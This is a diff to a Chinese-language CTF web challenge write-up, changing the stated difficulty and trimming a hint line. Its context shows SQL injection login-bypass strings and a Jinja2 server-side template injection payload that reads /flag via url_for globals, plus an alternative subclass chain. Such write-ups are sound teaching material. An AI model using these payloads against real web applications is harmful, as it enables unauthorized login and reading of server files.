@@ -2,7 +2,7 @@
 
 * **题目类型：** WEB
 
-* **题目难度：** 入门-中等
+* **题目难度：** 入门
 
 * **出题人：** fearless123
 
@@ -23,7 +23,7 @@
 
 ```
 username: admin' --     (任意密码)
-password: ' OR '1'='1' --     (任意用户名,两种形态均可)
+password: ' OR '1'='1' --   (任意用户名,两种形态均可)
 ```
 
 登录后是公告渲染页,每次提交渲染都要先过一次滑块验证(一次性 token,提交即作废)。模板框就是 SSTI 入口,先试回显:
@@ -38,4 +38,4 @@ Flask 上下文里有 `url_for`,经 `__globals__` 到 `__builtins__` 的 `open` 
 {{ url_for.__globals__['__builtins__']['open']('/flag').read() }}
 ```
 
-备选链(不依赖 Flask 上下文):`().__class__.__bases__[0].__subclasses__()` 定位文件类;页面无任何模板语法提示,发现注入靠自己尝试。
+备选链(不依赖 Flask 上下文):`().__class__.__bases__[0].__subclasses__()`
